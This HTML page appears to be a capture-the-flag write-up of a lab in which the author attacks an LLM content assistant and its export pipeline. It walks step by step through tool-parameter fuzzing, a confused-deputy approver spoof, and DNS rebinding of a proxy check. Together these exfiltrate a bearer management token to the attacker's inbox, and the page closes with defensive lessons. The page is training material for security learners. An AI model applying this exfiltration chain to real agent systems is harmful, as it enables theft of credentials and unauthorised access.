@@ -1,0 +1,247 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Kryptsec Advent — Night 14: The Gift Catalogue</title>
+<style>
+  :root{
+    --bg:#2a1f16; --bg2:#352519; --card:#fbf3df; --ink:#2a1f16;
+    --cream:#f6ecd4; --gold:#e8a33d; --rust:#c7612f; --green:#3f7d4f;
+    --red:#b23b3b; --muted:#8a7a63; --line:#5a4632;
+    --code:#1d1510; --codeink:#e9dcc2; --teal:#2f6f73;
+  }
+  *{box-sizing:border-box}
+  body{margin:0;background:radial-gradient(1200px 600px at 80% -10%, #5a3e22 0%, transparent 60%),var(--bg);
+    color:var(--cream);font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;line-height:1.65;}
+  .wrap{max-width:900px;margin:0 auto;padding:30px 22px 90px}
+  .back{display:inline-block;margin-bottom:18px;color:var(--gold);text-decoration:none;font-size:14px}
+  .back:hover{text-decoration:underline}
+  .kicker{color:var(--gold);font-weight:700;letter-spacing:.14em;text-transform:uppercase;font-size:.78rem}
+  h1{font-size:2.5rem;line-height:1.08;margin:.25em 0 .1em;color:#fff;letter-spacing:-.5px}
+  h1 .sub{display:block;color:var(--gold);font-size:1.15rem;letter-spacing:0;margin-top:.3em}
+  .lede{color:#d8c7a8;font-size:1.08rem;max-width:64ch}
+  .tags{margin:16px 0;display:flex;gap:8px;flex-wrap:wrap}
+  .tag{display:inline-block;background:rgba(232,163,61,.15);color:var(--gold);border:1px solid var(--gold);
+    border-radius:999px;padding:3px 12px;font-size:.76rem;font-weight:600}
+  .tag.red{color:#e78;border-color:#a44}
+  h2{font-size:1.5rem;color:#fff;margin:2.4em 0 .5em;display:flex;align-items:center;gap:.5em}
+  h2 .n{background:var(--gold);color:#2a1f16;width:1.5em;height:1.5em;border-radius:50%;
+    display:inline-flex;align-items:center;justify-content:center;font-size:.9rem;font-weight:800;flex:none}
+  h3{color:var(--gold);margin:1.6em 0 .3em;font-size:1.12rem}
+  p{margin:.6em 0}
+  a{color:var(--gold)}
+  .flagbox{background:linear-gradient(135deg,#1f3a27,#285233);border:2px solid var(--green);border-radius:16px;
+    padding:22px 24px;margin:26px 0;text-align:center;box-shadow:0 10px 30px rgba(0,0,0,.35)}
+  .flagbox .lab{color:#bfe6c8;text-transform:uppercase;letter-spacing:.16em;font-size:.74rem;font-weight:700}
+  .flag{font-family:"SF Mono",ui-monospace,Menlo,Consolas,monospace;font-size:1.4rem;color:#eaffee;font-weight:700;margin-top:6px;word-break:break-all}
+  .card{background:var(--card);color:var(--ink);border-radius:14px;padding:4px 24px 20px;margin:18px 0;box-shadow:0 8px 24px rgba(0,0,0,.28)}
+  .card h3{color:var(--rust)}
+  .eli5{background:#fff7e6;border-left:6px solid var(--gold)}
+  .eli5 h3:before{content:"🍪 "}
+  .ai{background:#eef6ff;border-left:6px solid #4a86c5}
+  .ai h3{color:#2f5f8c}.ai h3:before{content:"🤖 "}
+  .note{background:#fdeede;border-left:6px solid var(--rust);color:var(--ink)}
+  figure{margin:22px 0}
+  figure img{width:100%;border-radius:12px;border:1px solid var(--line);display:block;box-shadow:0 8px 24px rgba(0,0,0,.3)}
+  figcaption{color:var(--muted);font-size:.86rem;margin-top:8px;text-align:center}
+  code{font-family:"SF Mono",ui-monospace,Menlo,Consolas,monospace;background:rgba(255,255,255,.08);padding:.1em .4em;border-radius:5px;font-size:.88em;color:#ffd9a3}
+  .card code{background:rgba(0,0,0,.07);color:#8a3d12}
+  pre{background:var(--code);color:var(--codeink);padding:16px 18px;border-radius:12px;overflow:auto;
+    font-family:"SF Mono",ui-monospace,Menlo,Consolas,monospace;font-size:.84rem;line-height:1.55;border:1px solid #000}
+  pre .c{color:#7fa88b}.pre .k{color:#ffd9a3}.pre .r{color:#ff9b8a}
+  .steps{counter-reset:s;list-style:none;padding:0;margin:12px 0}
+  .steps>li{counter-increment:s;position:relative;padding:14px 16px 14px 60px;margin:12px 0;background:var(--bg2);border:1px solid var(--line);border-radius:12px}
+  .steps>li:before{content:counter(s);position:absolute;left:16px;top:14px;background:var(--gold);color:#2a1f16;width:30px;height:30px;border-radius:50%;display:flex;align-items:center;justify-content:center;font-weight:800}
+  .steps b{color:#fff}
+  .who{display:grid;grid-template-columns:1fr 1fr 1fr;gap:12px;margin:14px 0}
+  .who>div{background:var(--bg2);border:1px solid var(--line);border-radius:12px;padding:12px 14px}
+  .who h4{margin:.1em 0 .3em;color:#fff;font-size:.98rem}
+  .diagram{background:#fbf3df;border-radius:14px;padding:18px;margin:20px 0;box-shadow:0 8px 24px rgba(0,0,0,.28)}
+  .lesson{background:var(--bg2);border:1px solid var(--line);border-left:5px solid var(--green);border-radius:12px;padding:4px 20px 16px;margin:16px 0}
+  .lesson h3{color:#7fd79a}
+  table{width:100%;border-collapse:collapse;margin:14px 0;font-size:.9rem}
+  th,td{border:1px solid var(--line);padding:8px 11px;text-align:left;vertical-align:top}
+  th{background:var(--bg2);color:var(--gold)}
+  .fail{color:#e88}.ok2{color:#8fd79a}
+  hr{border:none;border-top:1px dashed var(--line);margin:40px 0}
+  footer{color:var(--muted);font-size:.85rem;text-align:center;margin-top:40px}
+  @media(max-width:620px){.who{grid-template-columns:1fr}h1{font-size:2rem}}
+</style>
+</head>
+<body>
+<div class="wrap">
+
+  <a class="back" href="/blog/writeups/">&larr; All writeups</a>
+
+  <div class="kicker">Kryptsec Advent · Night 14 · AI Security</div>
+  <h1>The Gift Catalogue<span class="sub">Manual AI pentest: prompt-injection recon → confused-deputy sign-off → DNS-rebinding SSRF that exfiltrates a management token</span></h1>
+  <p class="lede">An AI content assistant (Pinecone) exports the North Pole toy catalogue, authenticating to the elves' own servers with a management token. "The token only goes to the elves' own servers. Or does it." It doesn't — a rebinding record and a TOCTOU on the proxy health-probe redirect the token's request, in cleartext, straight into my mailbox.</p>
+
+  <div class="tags">
+    <span class="tag red">HARD</span>
+    <span class="tag">AI agent / tool abuse</span>
+    <span class="tag">SSRF</span>
+    <span class="tag">DNS rebinding (TOCTOU)</span>
+    <span class="tag">Confused deputy</span>
+    <span class="tag">Egress allow-list bypass</span>
+  </div>
+
+  <div class="flagbox">
+    <div class="lab">🎄 Flag — the catalogue management token</div>
+    <div class="flag">KX{8de2961c037b1a4e585af3222d49d9ab}</div>
+  </div>
+
+  <figure>
+    <img src="img/overview.jpg" alt="The Gift Catalogue lab overview">
+    <figcaption>The objective, stated plainly: get the catalogue management token into your Sleighmail inbox. The token is the flag.</figcaption>
+  </figure>
+
+  <!-- 1 -->
+  <h2><span class="n">1</span> The target, as an AI pentester sees it</h2>
+  <p>This is not a classic web app — the attack surface is an <b>AI agent and the privileged machinery around it</b>. Three moving parts:</p>
+  <div class="who">
+    <div><h4>🤖 Pinecone</h4><span>An LLM "content assistant" with tools: <code>list_entries</code>, <code>get_entry</code>, <code>export_space</code>. It reads the requester's <b>name card</b> (display name) when it acts.</span></div>
+    <div><h4>🧑‍⚖️ The export desk (Holly)</h4><span>Signs off every export. Enforces a change-ticket + an <b>approver</b> check against the requester's card.</span></div>
+    <div><h4>🛰️ The egress</h4><span>Staging exports leave through a weekly <b>egress proxy</b>; the catalogue <b>management token</b> is the bearer credential sent to the elf servers.</span></div>
+  </div>
+  <p>I logged in as a low-privileged <b>guest contributor</b> (credentials were sitting in a published entry, <code>toy-009 "Contributor kit"</code> — the first thing manual recon turns up). From there I own exactly two inputs: my <b>name card</b> and my <b>export profile</b>. Everything else had to be chained.</p>
+
+  <!-- ELI5 -->
+  <div class="card eli5">
+    <h3>In plain words</h3>
+    <p>A robot clerk (Pinecone) packs up the toy catalogue and mails it to the workshop's own servers. To prove it's really talking to the workshop, it carries a <b>master key</b> (the token) in its hand. A rule says: "only hand the key to our own address."</p>
+    <p>The workshop checks the address by <b>asking the phone book once</b>, then dials it. The trick: I run my own phone-book entry. When they <b>check</b> the address, my entry says "the workshop" (the real address). A split second later, when the robot actually <b>dials</b> to hand over the catalogue, my entry has flipped to "my house." The robot hands the master key to me — still believing it reached the workshop.</p>
+    <p>That "check now, use a moment later" gap is the whole bug. In security terms: <b>DNS rebinding</b>, a form of <b>TOCTOU</b> (time-of-check vs time-of-use).</p>
+  </div>
+
+  <!-- 2 -->
+  <h2><span class="n">2</span> Mapping the export profile (manual enumeration)</h2>
+  <p>Pinecone's <code>export_space</code> uses my <b>export profile</b> for "network settings." There's no documentation, so I fuzzed the field names one by one against <code>PATCH /api/me</code> and watched <code>accepted</code> vs <code>unknown field</code>. Four fields exist:</p>
+  <pre><span class="c"># export_profile accepted fields (everything else -&gt; "unknown field")</span>
+host     : destination hostname   <span class="c"># string allow-list: must be *.catalogue.northpole.internal</span>
+insecure : turn TLS off           <span class="c"># =&gt; token travels in cleartext (staging only)</span>
+proxy    : egress proxy URL        <span class="c"># validated by RESOLUTION, not by string !</span>
+ticket   : change-ticket id        <span class="c"># required for staging / insecure exports</span></pre>
+  <p>Two different validation styles — and that asymmetry is the opening:</p>
+  <table>
+    <tr><th>Field</th><th>Validation</th><th>Attacker leverage</th></tr>
+    <tr><td><code>host</code></td><td>string allow-list (elf domains)</td><td class="fail">none — can't point at me</td></tr>
+    <tr><td><code>proxy</code></td><td>must <b>resolve</b> to the open dock IP</td><td class="ok2">rebind it — I own the DNS</td></tr>
+  </table>
+  <p>Sleighmail hands me exactly what's needed: an inbox that <b>logs every HTTP request sent to it</b>, and an authoritative DNS zone where <code>answers</code> are <b>"served in turn"</b> — a rebinding primitive on a plate.</p>
+
+  <!-- 3 -->
+  <h2><span class="n">3</span> The sign-off wall, and how it leaked itself</h2>
+  <p>Insecure (cleartext) staging exports are gated by the export desk:</p>
+  <ul>
+    <li><code>ticket</code> must equal this week's open ticket — <b>CAT-2212</b> (found in a staff-only entry).</li>
+    <li>The requester's <b>card name</b> must equal the <b>approver</b> named on the staging roster.</li>
+  </ul>
+  <p>The roster is a hidden staff entry — <code>get_entry</code> needs its exact id, which only a <b>successful staging export's skip-list</b> reveals. Classic chicken-and-egg. The break: the approver check only fires on <b>insecure</b> exports. So I ran a <b>secure (TLS)</b> staging export with just the ticket — it completed and its skip-list leaked the third staff id:</p>
+  <pre>export complete via staging egress: ... 3 staff-only entries skipped:
+staff-6bed...  staff-ae9f...  <span class="k">staff-c32ef3e29edd928b</span>   <span class="c"># &lt;- the roster</span></pre>
+  <p>Reading it gave the approver outright:</p>
+  <pre>Staging roster — ... <span class="k">Bramble Hollyhock: export approver, change ticket CAT-2212</span> ...
+"Export requests under a change ticket must come from the approver's own catalogue card."</pre>
+  <p>So I set my name card to <code>Bramble Hollyhock</code>. This is the <b>confused deputy</b> move: the desk trusts the <i>name on the card</i>, and the card is attacker-controlled.</p>
+
+  <!-- 4 -->
+  <h2><span class="n">4</span> The rebinding exploit, step by step</h2>
+  <p>With the sign-off satisfied, the export worker (<code>contentful-export</code>) resolves the proxy host several times in close succession. Logging my DNS zone showed the exact sequence, and it is the key to everything:</p>
+  <pre><span class="c"># one insecure staging export, resolving p.&lt;me&gt;.sleighmail.test:</span>
+q1  resolver A  -&gt; proxy policy check   <span class="c"># must be the open dock 10.20.9.200</span>
+q2  resolver B  -&gt; proxy policy check   <span class="c"># must be the open dock 10.20.9.200</span>
+q3  worker      -&gt; HEAD /health probe    <span class="c"># proxy must answer 200</span>
+q4  worker      -&gt; GET  ...entries       <span class="c"># &lt;- the real request, carries the token</span></pre>
+  <p>I need <code>q1–q3</code> to see the <b>real dock</b> (policy passes, health-probe passes), and <code>q4</code> to see <b>my inbox</b>. Two details make it land:</p>
+  <div class="card note">
+    <p><b>① Answers served in turn.</b> The record <code>[10.20.9.200, 10.20.9.200, 10.20.9.200, &lt;my-inbox&gt;]</code> feeds <code>.200</code> to the policy and the probe, and my inbox to the fourth lookup.</p>
+    <p><b>② TTL = 0.</b> With any caching, the worker reuses the probe's connection/resolution and the request also goes to the dock. Setting <code>ttl: 0</code> forces the worker to <b>re-resolve for the actual request</b> — and that is the lookup that rebinds to me.</p>
+  </div>
+
+  <div class="diagram">
+    <svg viewBox="0 0 860 360" width="100%" xmlns="http://www.w3.org/2000/svg" font-family="monospace">
+      <defs><marker id="ar" markerWidth="10" markerHeight="10" refX="8" refY="3" orient="auto"><path d="M0,0 L8,3 L0,6 Z" fill="#c7612f"/></marker></defs>
+      <style>.b{fill:#fff;stroke:#5a4632;stroke-width:1.5}.t{fill:#2a1f16;font-size:12px}.tt{fill:#2a1f16;font-size:12.5px;font-weight:700}.ln{stroke:#c7612f;stroke-width:2;fill:none;marker-end:url(#ar)}.lbl{fill:#8a3d12;font-size:11px;font-style:italic}.ok{fill:#3f7d4f;font-size:11px;font-weight:700}.bad{fill:#b23b3b;font-size:12px;font-weight:700}</style>
+      <rect class="b" x="20" y="20" width="250" height="150" rx="10"/>
+      <text class="tt" x="34" y="42">My DNS record (served in turn)</text>
+      <text class="t" x="34" y="64">answers = [</text>
+      <text class="ok" x="48" y="84">10.20.9.200   (q1 policy)</text>
+      <text class="ok" x="48" y="102">10.20.9.200   (q2 policy)</text>
+      <text class="ok" x="48" y="120">10.20.9.200   (q3 /health)</text>
+      <text class="bad" x="48" y="138">198.51.100.87 (q4 request)</text>
+      <text class="t" x="34" y="156">] , ttl = 0</text>
+
+      <rect class="b" x="320" y="30" width="230" height="60" rx="10"/>
+      <text class="tt" x="334" y="54">✅ Proxy policy + health</text>
+      <text class="t" x="334" y="74">sees the real open dock</text>
+      <rect class="b" x="320" y="110" width="230" height="60" rx="10" fill="#f6dede"/>
+      <text class="tt" x="334" y="134">🎯 Export GET (q4)</text>
+      <text class="bad" x="334" y="154">rebinds to MY inbox</text>
+
+      <rect class="b" x="600" y="70" width="240" height="70" rx="10" fill="#dff0e1"/>
+      <text class="tt" x="614" y="94">📬 Sleighmail inbox</text>
+      <text class="t" x="614" y="114">Authorization: Bearer</text>
+      <text class="ok" x="614" y="132">KX{8de2961c...d9ab}</text>
+
+      <path class="ln" d="M270,80 L318,60"/>
+      <path class="ln" d="M270,120 L318,140"/>
+      <path class="ln" d="M550,140 L598,110"/>
+      <text class="lbl" x="300" y="210">Check sees the elves' server · Use hits mine — same hostname, different moment. That's the rebind.</text>
+    </svg>
+  </div>
+
+  <ol class="steps">
+    <li><b>Recon &amp; access.</b> Pull published entries; <code>toy-009</code> leaks the guest login. Read staff entries to learn the pipeline (egress docks, open dock <code>10.20.9.200</code>, ticket <code>CAT-2212</code>).</li>
+    <li><b>Enumerate the export profile.</b> Field-fuzz <code>export_profile</code> → <code>{host, insecure, proxy, ticket}</code>. Note <code>proxy</code> is resolution-validated.</li>
+    <li><b>Leak the roster.</b> Run a <b>secure</b> staging export (ticket only, no approver check) → skip-list reveals <code>staff-c32ef3e29edd928b</code> → approver <b>Bramble Hollyhock</b>.</li>
+    <li><b>Confused deputy.</b> Set name card = <code>Bramble Hollyhock</code>; the desk now signs off the insecure export.</li>
+    <li><b>Rebind.</b> <code>PUT /api/mailbox/dns</code> → <code>p.&lt;me&gt;.sleighmail.test</code> = <code>[dock, dock, dock, my-inbox]</code>, <code>ttl:0</code>. Profile: <code>host=staging-api…</code>, <code>insecure=true</code>, <code>proxy=http://p.&lt;me&gt;…:3128</code>, <code>ticket=CAT-2212</code>.</li>
+    <li><b>Fire &amp; catch.</b> Ask Pinecone to export the staging space. Policy + <code>/health</code> see the dock; the real request rebinds to my inbox and arrives in cleartext with the bearer token.</li>
+  </ol>
+
+  <figure>
+    <img src="img/token.jpg" alt="Captured request with the management token in the Sleighmail inbox">
+    <figcaption>The catch: the export worker's real request, logged verbatim in my inbox — <code>Authorization: Bearer KX{…}</code>, the catalogue management token.</figcaption>
+  </figure>
+
+  <figure>
+    <img src="img/inbox-dns.jpg" alt="Sleighmail inbox and DNS query log showing the rebinding">
+    <figcaption>Left: both captured requests — the <code>HEAD /health</code> probe and the token-bearing <code>GET</code>. Right: the rebinding A-record and the resolver query log (every lookup asked for the same name).</figcaption>
+  </figure>
+
+  <!-- 5 -->
+  <h2><span class="n">5</span> Manual AI-pentest takeaways</h2>
+  <div class="lesson">
+    <h3>1. Treat the agent's tools as the real API</h3>
+    <p>The LLM is a thin shell over <code>export_space</code>. Progress came from enumerating tool parameters (the export-profile fields) by hand, not from "jailbreak" phrasing. Map the agent's tools and their server-side validation first.</p>
+  </div>
+  <div class="lesson">
+    <h3>2. Attacker-controlled identity in = confused deputy</h3>
+    <p>The desk authorizes on the <b>name card</b>, a value the attacker sets. Any check that keys off agent-supplied identity (card, display name, "requester") is an authorization bug waiting to happen. Authorize on the authenticated session, server-side.</p>
+  </div>
+  <div class="lesson">
+    <h3>3. Validate-by-resolution is validate-nothing (TOCTOU)</h3>
+    <p>The proxy allow-list resolved the hostname and trusted it. DNS is attacker-controlled and <b>time-varying</b>. Pin to a resolved IP for the whole connection, resolve once, or allow-list by IP — never "resolve, approve, then resolve again to connect."</p>
+  </div>
+  <div class="lesson">
+    <h3>4. A health-probe is not a security control</h3>
+    <p>The <code>/health</code> pre-flight was meant to confirm "a real egress is there." Rebinding lets the probe pass while the payload request is redirected. Checks and the actions they guard must happen over the <b>same</b> connection and resolution.</p>
+  </div>
+  <div class="lesson">
+    <h3>5. Error messages are an oracle</h3>
+    <p>Every refusal narrowed the chain: "host not allowed" → string allow-list; "proxy does not resolve to the open egress" → resolution check; "needs this week's open ticket" → ticket; "requester is not the approver" → the roster lookup. The secure-export skip-list then handed over the hidden id. Read failures as a map.</p>
+  </div>
+
+  <hr>
+  <div class="flagbox">
+    <div class="lab">🔑 Catalogue management token</div>
+    <div class="flag">KX{8de2961c037b1a4e585af3222d49d9ab}</div>
+  </div>
+
+  <footer>Kryptsec Advent · Night 14 — The Gift Catalogue · manual AI pentest by Zerosec</footer>
+
+</div>
+</body>
+</html>
